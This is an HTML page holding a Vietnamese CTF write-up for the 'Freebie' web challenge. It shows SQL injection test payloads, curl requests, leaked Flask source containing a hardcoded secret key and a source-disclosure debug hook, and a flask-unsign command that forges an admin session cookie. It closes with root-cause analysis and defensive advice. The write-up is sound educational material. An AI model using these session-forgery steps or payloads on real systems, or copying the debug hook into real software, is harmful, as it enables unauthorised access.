@@ -1,0 +1,311 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="theme-color" content="#090b0b">
+  <title>Freebie | Hoang Ngoc Lam</title>
+  <meta name="description" content="Từ lỗi lộ source đến khôi phục Flask secret key, giả mạo session admin và vượt qua broken access control.">
+  <link rel="stylesheet" href="../../../static/css/writeup.css">
+</head>
+<body>
+  <div class="noise" aria-hidden="true"></div>
+  <header class="article-header">
+    <a class="brand" href="../../../">HL<span>//</span>SEC</a>
+    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+  </header>
+  <main>
+    <section class="article-hero">
+      <div class="article-kicker"><span>LYKN CTF 2026</span><span>Web</span></div>
+      <h1>Freebie</h1>
+      <p class="article-summary">Từ lỗi lộ source đến khôi phục Flask secret key, giả mạo session admin và vượt qua broken access control.</p>
+      <div class="article-meta">
+        <span>2026-07-19</span>
+        <span>11 phút</span>
+        <span>Easy / Medium</span>
+        <span>Hoàn tất</span>
+      </div>
+      <div class="skill-tags"><span>Information disclosure</span><span>Flask session</span><span>Access control</span></div>
+    </section>
+    
+    <div class="article-layout">
+      <article class="writeup-body"><p><strong>Category:</strong> Web<br><strong>Difficulty:</strong> Easy/Medium<br><strong>Flag:</strong> <code>LYKNCTF{60f73dea27634a2fb2f8cd57852f80f6}</code><br><strong>Lỗi chính:</strong> Information Disclosure + Flask Session Forgery + Broken Access Control<br><strong>Hint:</strong> <code>Human error is the weakest link.</code></p>
+<hr>
+<h2 id="1-tong-quan-thu-thach">1. Tổng quan thử thách</h2>
+<p>Bài <strong>Freebie</strong> là một thử thách Web có giao diện đơn giản: người dùng có thể đăng ký, đăng nhập và truy cập trang <code>/flag</code>. Khi đăng nhập bằng tài khoản thường, trang <code>/flag</code> trả về thông báo chỉ admin mới được xem nội dung classified.</p>
+<p>Điểm đáng chú ý là phần mô tả của challenge:</p>
+<blockquote>
+<p>Human error is the weakest link.</p>
+</blockquote>
+<p>Câu hint này gợi ý rằng lỗi không nằm ở brute force hay kỹ thuật quá phức tạp, mà nằm ở một sai sót vận hành/lập trình rất đời thường: developer để lộ thứ không nên để lộ trong môi trường production.</p>
+<hr>
+<h2 id="2-recon-giao-dien-ban-dau">2. Recon giao diện ban đầu</h2>
+<p>Trang chủ hiển thị hệ thống <code>SECURE SYSTEM v2.4</code> với hai chức năng chính:</p>
+<ul>
+<li><code>/login</code> — Authenticate</li>
+<li><code>/flag</code> — View Classified</li>
+</ul>
+<p>Source HTML trang chủ cũng xác nhận các đường dẫn này:</p>
+<pre><code class="language-html">&lt;a href=&quot;/login&quot;&gt; Authenticate&lt;/a&gt;
+&lt;a href=&quot;/flag&quot;&gt; View Classified&lt;/a&gt;
+</code></pre>
+<p>Các file static như <code>/static/script.js</code> và <code>/static/style.css</code> chỉ phục vụ giao diện, không có logic bảo mật hoặc secret rõ ràng.</p>
+<h3 id="hinh-anh-recon">Hình ảnh recon</h3>
+<p><img src="../../../static/img/lyknctf/freebie/images/01_1fc35241-3baf-457e-9f65-92850fa097b0.png" alt="Challenge Freebie trên nền tảng CTF, gợi ý chính: “Human error is the weakest link.”"></p>
+<p><em>Hình 1: Challenge Freebie trên nền tảng CTF, gợi ý chính: “Human error is the weakest link.”</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/02_da51943c-8700-40cd-9756-a79d847fc5e8.png" alt="Trang chủ Secure System v2.4 với hai chức năng Authenticate và View Classified."></p>
+<p><em>Hình 2: Trang chủ Secure System v2.4 với hai chức năng Authenticate và View Classified.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/03_ebf10c01-eb32-4db0-8329-fe2a47e301a6.png" alt="Source HTML trang chủ cho thấy các route chính /login và /flag."></p>
+<p><em>Hình 3: Source HTML trang chủ cho thấy các route chính /login và /flag.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/04_c4b49f03-38cf-48f0-a607-42cdf8e3c6cd.png" alt="File /static/script.js chỉ xử lý hiệu ứng typewriter phía client, không có secret."></p>
+<p><em>Hình 4: File /static/script.js chỉ xử lý hiệu ứng typewriter phía client, không có secret.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/05_37fbe227-2187-4824-9a7e-52be32a50944.png" alt="Trang đăng nhập của hệ thống."></p>
+<p><em>Hình 5: Trang đăng nhập của hệ thống.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/06_b1da1bbe-f0fc-4464-aa91-37c1223dc8a6.png" alt="File /static/style.css, chỉ chứa CSS giao diện."></p>
+<p><em>Hình 6: File /static/style.css, chỉ chứa CSS giao diện.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/07_d52450c4-b67e-48fb-81a4-ffc336e09aca.png" alt="Trang đăng ký user mới."></p>
+<p><em>Hình 7: Trang đăng ký user mới.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/08_c315f106-cbfb-4f09-aecf-13ea8c8343fb.png" alt="Login bằng user thường."></p>
+<p><em>Hình 8: Login bằng user thường.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/09_6313c866-55e0-41f9-991d-6452df962ba5.png" alt="Truy cập /flag bằng user thường bị từ chối, chỉ admin được xem."></p>
+<p><em>Hình 9: Truy cập /flag bằng user thường bị từ chối, chỉ admin được xem.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/10_de5bee75-335d-4240-83a1-ef57456ebab6.png" alt="Đăng ký tài khoản admin bị chặn bởi logic ứng dụng."></p>
+<p><em>Hình 10: Đăng ký tài khoản admin bị chặn bởi logic ứng dụng.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/11_f676d589-ce71-4572-9acd-5e0658ec4a84.png" alt="Endpoint debug làm lộ source code Flask và secret_key."></p>
+<p><em>Hình 11: Endpoint debug làm lộ source code Flask và secret_key.</em></p>
+<p><img src="../../../static/img/lyknctf/freebie/images/12_eb9c8628-067f-4524-819d-9257b1dafcdd.png" alt="Kết quả dirsearch phát hiện /debug/pprof/goroutine?debug=1."></p>
+<p><em>Hình 12: Kết quả dirsearch phát hiện /debug/pprof/goroutine?debug=1.</em></p>
+<hr>
+<h2 id="3-kiem-tra-chuc-nang-dang-ky-va-dang-nhap">3. Kiểm tra chức năng đăng ký và đăng nhập</h2>
+<p>Đầu tiên, mình đăng ký tài khoản thường:</p>
+<pre><code class="language-bash">curl -i -c cookie.txt \
+  -d &quot;username=test&quot; \
+  -d &quot;password=test123&quot; \
+  &quot;$BASE/register&quot;
+</code></pre>
+<p>Sau đó đăng nhập:</p>
+<pre><code class="language-bash">curl -i -b cookie.txt -c cookie.txt \
+  -d &quot;username=test&quot; \
+  -d &quot;password=test123&quot; \
+  &quot;$BASE/login&quot;
+</code></pre>
+<p>Khi truy cập <code>/flag</code>, server trả về:</p>
+<pre><code class="language-text">ACCESS DENIED
+Hello, test. This section is locked.
+Only admin can view this page.
+</code></pre>
+<p>Điều này cho thấy logic phân quyền nhiều khả năng đang dựa vào username trong session.</p>
+<hr>
+<h2 id="4-thu-huong-don-gian-dang-ky-admin">4. Thử hướng đơn giản: đăng ký admin</h2>
+<p>Vì <code>/flag</code> yêu cầu user là <code>admin</code>, hướng thử đầu tiên là đăng ký tài khoản admin:</p>
+<pre><code class="language-bash">curl -i -c cookie.txt \
+  -d &quot;username=admin&quot; \
+  -d &quot;password=test123&quot; \
+  &quot;$BASE/register&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">Error: Registration for the &#39;admin&#39; account is prohibited.
+</code></pre>
+<p>Tiếp tục thử login trực tiếp admin:</p>
+<pre><code class="language-bash">curl -i -c cookie.txt \
+  -d &quot;username=admin&quot; \
+  -d &quot;password=test123&quot; \
+  &quot;$BASE/login&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">Error 403: Admin login via web interface is disabled.
+</code></pre>
+<p>Như vậy developer đã cố tình chặn username <code>admin</code> ở register và login.</p>
+<hr>
+<h2 id="5-loai-tru-cac-huong-khong-dung">5. Loại trừ các hướng không đúng</h2>
+<h3 id="51-sql-injection">5.1. SQL Injection</h3>
+<p>Thử một số payload SQLi phổ biến:</p>
+<pre><code class="language-text">admin&#39;-- -
+admin&#39; -- -
+admin&#39;/*
+&#39; OR username=&#39;admin&#39;-- -
+</code></pre>
+<p>Kết quả đều là:</p>
+<pre><code class="language-text">Invalid credentials or user does not exist.
+</code></pre>
+<p>Nhánh SQLi không khả thi.</p>
+<h3 id="52-username-casespace-bypass">5.2. Username case/space bypass</h3>
+<p>Thử:</p>
+<pre><code class="language-text">admin 
+ admin
+admin\t
+admin\n
+ADMIN
+Admin
+</code></pre>
+<p>Các username này đăng ký và đăng nhập được, nhưng <code>/flag</code> vẫn báo access denied:</p>
+<pre><code class="language-text">Hello, Admin. This section is locked.
+Only admin can view this page.
+</code></pre>
+<p>Điều này cho thấy route <code>/flag</code> kiểm tra rất chính xác:</p>
+<pre><code class="language-python">if user == &#39;admin&#39;:
+</code></pre>
+<p>Không có normalize kiểu <code>.strip()</code> hay <code>.lower()</code>.</p>
+<h3 id="53-ssti">5.3. SSTI</h3>
+<p>Thử username:</p>
+<pre><code class="language-text">{{7*7}}
+</code></pre>
+<p>Khi vào <code>/flag</code>, server in nguyên văn:</p>
+<pre><code class="language-text">Hello, {{7*7}}. This section is locked.
+</code></pre>
+<p>Nếu có SSTI thì kết quả phải là <code>49</code>, nên nhánh SSTI cũng bị loại.</p>
+<hr>
+<h2 id="6-phat-hien-flask-signed-session">6. Phát hiện Flask signed session</h2>
+<p>Sau khi login user thường, cookie nhận được có dạng:</p>
+<pre><code class="language-text">session=eyJ1c2VybmFtZSI6InRlc3QifQ.akvR6Q.-zBonHf8qURp3uQ9T1t5MArHehw
+</code></pre>
+<p>Decode bằng <code>flask-unsign</code>:</p>
+<pre><code class="language-bash">flask-unsign --decode --cookie &quot;$C&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-python">{&#39;username&#39;: &#39;test&#39;}
+</code></pre>
+<p>Điểm quan trọng: Flask session mặc định là <strong>signed cookie</strong>. Nó không mã hóa dữ liệu, chỉ ký để chống sửa đổi. Nếu attacker biết <code>secret_key</code>, attacker có thể ký lại cookie tùy ý.</p>
+<p>Mục tiêu khi đó là tạo cookie:</p>
+<pre><code class="language-python">{&#39;username&#39;: &#39;admin&#39;}
+</code></pre>
+<p>Nhưng để làm được cần tìm <code>app.secret_key</code>.</p>
+<hr>
+<h2 id="7-phat-hien-endpoint-debug-bi-bo-quen">7. Phát hiện endpoint debug bị bỏ quên</h2>
+<p>Dùng <code>dirsearch</code>, mình phát hiện endpoint đáng ngờ:</p>
+<pre><code class="language-text">200 - /debug/pprof/goroutine?debug=1
+</code></pre>
+<p>Khi truy cập endpoint này, server trả về source code Flask. Đây là lỗi nghiêm trọng vì trong source có đoạn:</p>
+<pre><code class="language-python">@app.before_request
+def before_request():
+    if &quot;debug&quot; in request.args:
+        try:
+            with open(__file__, &#39;r&#39;) as f:
+                source_code = f.read()
+            return f&quot;{source_code}&quot;
+        except Exception as e:
+            print(f&quot;Error reading file: {e}&quot;)
+</code></pre>
+<p>Vấn đề nằm ở <code>before_request</code>: trước mọi request, nếu URL có tham số <code>debug</code>, server đọc chính file source hiện tại bằng <code>__file__</code> rồi trả về cho client.</p>
+<p>Nói dễ hiểu: developer đã để một “cửa debug” trong production. Chỉ cần URL có <code>?debug=1</code>, source code bị lộ.</p>
+<hr>
+<h2 id="8-secret-key-bi-lo">8. Secret key bị lộ</h2>
+<p>Trong source code bị lộ có dòng:</p>
+<pre><code class="language-python">app.secret_key = &quot;sup3r_s3cr3t_ctf_k3y_727&quot;
+</code></pre>
+<p>Đây là chìa khóa dùng để ký Flask session.</p>
+<p>Một khi secret key bị lộ, session không còn đáng tin nữa. Attacker có thể tự tạo session hợp lệ với bất kỳ nội dung nào, miễn ký bằng đúng secret.</p>
+<hr>
+<h2 id="9-forge-session-admin">9. Forge session admin</h2>
+<p>Tạo Flask session giả:</p>
+<pre><code class="language-bash">SECRET=&quot;sup3r_s3cr3t_ctf_k3y_727&quot;
+
+NEW=$(flask-unsign --sign \
+  --cookie &quot;{&#39;username&#39;:&#39;admin&#39;}&quot; \
+  --secret &quot;$SECRET&quot;)
+
+echo &quot;$NEW&quot;
+</code></pre>
+<p>Cookie được tạo:</p>
+<pre><code class="language-text">eyJ1c2VybmFtZSI6ImFkbWluIn0.akvX1A.CCk68c-5KDr4-svNSNBKVLfovAY
+</code></pre>
+<p>Gửi request tới <code>/flag</code> với cookie này:</p>
+<pre><code class="language-bash">curl -i -H &quot;Cookie: session=$NEW&quot; &quot;$BASE/flag&quot;
+</code></pre>
+<p>Server trả về:</p>
+<pre><code class="language-html">&lt;h2&gt;ACCESS GRANTED&lt;/h2&gt;
+&lt;p&gt;Welcome back, admin. Here are the classified documents:&lt;/p&gt;
+&lt;div class=&quot;flag-box&quot;&gt;
+    LYKNCTF{60f73dea27634a2fb2f8cd57852f80f6}
+&lt;/div&gt;
+</code></pre>
+<hr>
+<h2 id="10-flag">10. Flag</h2>
+<pre><code class="language-text">LYKNCTF{60f73dea27634a2fb2f8cd57852f80f6}
+</code></pre>
+<hr>
+<h2 id="11-root-cause">11. Root cause</h2>
+<p>Lỗi chính không phải là SQLi, không phải SSTI, cũng không phải brute force.</p>
+<p>Root cause là:</p>
+<ol>
+<li>Developer để debug logic trong production.</li>
+<li>Debug logic cho phép đọc source code qua request có tham số <code>debug</code>.</li>
+<li>Source code hardcode <code>app.secret_key</code>.</li>
+<li>Ứng dụng dùng Flask signed cookie để lưu <code>username</code>.</li>
+<li>Route <code>/flag</code> tin vào <code>session[&#39;username&#39;]</code>.</li>
+<li>Khi secret key bị lộ, attacker có thể forge session thành admin.</li>
+</ol>
+<p>Đoạn code nguy hiểm nhất:</p>
+<pre><code class="language-python">@app.before_request
+def before_request():
+    if &quot;debug&quot; in request.args:
+        with open(__file__, &#39;r&#39;) as f:
+            source_code = f.read()
+        return f&quot;{source_code}&quot;
+</code></pre>
+<p>Đoạn code phân quyền dễ bị bypass sau khi có secret:</p>
+<pre><code class="language-python">@app.route(&#39;/flag&#39;)
+def flag():
+    user = session.get(&#39;username&#39;)
+    if user == &#39;admin&#39;:
+        flag = os.environ.get(&#39;FLAG&#39;)
+        return render_template(&#39;flag.html&#39;, admin=True, flag=flag)
+</code></pre>
+<hr>
+<h2 id="12-bai-hoc-pentest">12. Bài học pentest</h2>
+<p>Bài này rất hay cho người mới học pentest web vì nó dạy một tư duy quan trọng:</p>
+<blockquote>
+<p>Không phải lúc nào cũng nên brute force. Hãy đọc hint, quan sát message lỗi và tìm sai sót vận hành.</p>
+</blockquote>
+<p>Khi thấy thông báo:</p>
+<pre><code class="language-text">Admin login via web interface is disabled.
+</code></pre>
+<p>và cookie Flask chứa:</p>
+<pre><code class="language-python">{&#39;username&#39;: &#39;test&#39;}
+</code></pre>
+<p>ta có thể suy luận:</p>
+<ul>
+<li>Nếu vào được admin bằng session thì có flag.</li>
+<li>Flask session cần secret key để ký.</li>
+<li>Hint nói “human error”, vậy có thể dev đã lộ secret ở source/debug/backup.</li>
+<li>Vì vậy cần enum endpoint và file bị bỏ quên.</li>
+</ul>
+<p>Đây là workflow thực tế trong pentest:</p>
+<pre><code class="language-text">Recon → Understand app flow → Test obvious paths → Eliminate wrong branches
+→ Find information disclosure → Abuse leaked secret → Privilege escalation
+</code></pre>
+<hr>
+<h2 id="13-cach-phong-chong">13. Cách phòng chống</h2>
+<p>Để tránh lỗi này trong ứng dụng thật:</p>
+<ul>
+<li>Không để debug endpoint trong production.</li>
+<li>Không hardcode <code>SECRET_KEY</code> trong source.</li>
+<li>Lưu secret trong biến môi trường hoặc secret manager.</li>
+<li>Không trả source code, stack trace hoặc config ra client.</li>
+<li>Rotate secret key ngay khi nghi ngờ bị lộ.</li>
+<li>Không chỉ dựa vào client-side signed session cho thông tin phân quyền nhạy cảm.</li>
+<li>Phân quyền nên kiểm tra role/user từ server-side database.</li>
+<li>Tách tài khoản admin khỏi luồng đăng nhập user thường nếu cần, nhưng phải kiểm soát chặt cả session và backend.</li>
+</ul>
+<hr>
+<h2 id="14-tom-tat-mot-dong">14. Tóm tắt một dòng</h2>
+<p>Bài <strong>Freebie</strong> khai thác lỗi debug endpoint bị bỏ quên làm lộ source code Flask, từ đó lấy <code>secret_key</code>, forge Flask session thành <code>admin</code> và đọc được flag.</p>
+</article>
+      <nav class="article-toc" aria-label="Mục lục">
+    <p class="toc-eyebrow">Mục lục bài viết</p>
+    <ol>
+      <li class="toc-level-2"><a href="#1-tong-quan-thu-thach">1. Tổng quan thử thách</a></li><li class="toc-level-2"><a href="#2-recon-giao-dien-ban-dau">2. Recon giao diện ban đầu</a></li><li class="toc-level-3"><a href="#hinh-anh-recon">Hình ảnh recon</a></li><li class="toc-level-2"><a href="#3-kiem-tra-chuc-nang-dang-ky-va-dang-nhap">3. Kiểm tra chức năng đăng ký và đăng nhập</a></li><li class="toc-level-2"><a href="#4-thu-huong-don-gian-dang-ky-admin">4. Thử hướng đơn giản: đăng ký admin</a></li><li class="toc-level-2"><a href="#5-loai-tru-cac-huong-khong-dung">5. Loại trừ các hướng không đúng</a></li><li class="toc-level-3"><a href="#51-sql-injection">5.1. SQL Injection</a></li><li class="toc-level-3"><a href="#52-username-casespace-bypass">5.2. Username case/space bypass</a></li><li class="toc-level-3"><a href="#53-ssti">5.3. SSTI</a></li><li class="toc-level-2"><a href="#6-phat-hien-flask-signed-session">6. Phát hiện Flask signed session</a></li><li class="toc-level-2"><a href="#7-phat-hien-endpoint-debug-bi-bo-quen">7. Phát hiện endpoint debug bị bỏ quên</a></li><li class="toc-level-2"><a href="#8-secret-key-bi-lo">8. Secret key bị lộ</a></li><li class="toc-level-2"><a href="#9-forge-session-admin">9. Forge session admin</a></li><li class="toc-level-2"><a href="#10-flag">10. Flag</a></li><li class="toc-level-2"><a href="#11-root-cause">11. Root cause</a></li><li class="toc-level-2"><a href="#12-bai-hoc-pentest">12. Bài học pentest</a></li><li class="toc-level-2"><a href="#13-cach-phong-chong">13. Cách phòng chống</a></li><li class="toc-level-2"><a href="#14-tom-tat-mot-dong">14. Tóm tắt một dòng</a></li>
+    </ol>
+  </nav>
+    </div>
+    <aside class="scope-note">
+      <strong>Phạm vi đạo đức.</strong>
+      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
+    </aside>
+  </main>
+  <footer>
+    <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
+    <a href="mailto:lamnhoang7805@gmail.com">lamnhoang7805@gmail.com</a>
+  </footer>
+</body>
+</html>
